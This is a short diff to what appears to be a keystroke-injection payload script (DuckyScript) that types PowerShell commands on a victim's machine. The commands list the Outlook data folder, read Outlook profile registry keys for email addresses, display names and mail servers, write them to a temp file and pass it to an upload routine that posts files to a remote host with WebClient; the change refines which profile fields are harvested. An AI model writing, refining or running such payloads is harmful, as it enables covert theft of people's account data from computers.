@@ -19,5 +19,6 @@ STRING  Net.WebClient).UploadFile($sg.u,'POST',$f)|Out-Null}catch{}}};$o=$env:TE
 STRING Item
 STRING  "$env:LOCALAPPDATA\Microsoft\Outlook" -EA 0|Select Name,Length,LastWriteTime|Out-File $o
 STRING  -Encoding utf8;Get-ItemProperty 'HKCU:\Software\Microsoft\Office\*\Outlook\Profiles\*' -EA
-STRING  0|Select *|Out-File $o -Append -Encoding utf8;UD $o 'outlook-export'"
+STRING  0|Select PSChildName,EMail,DisplayName,HomeServer|Format-List|Out-String|Out-File $o -Append
+STRING  -Encoding utf8;UD $o 'outlook-export'"
 ENTER
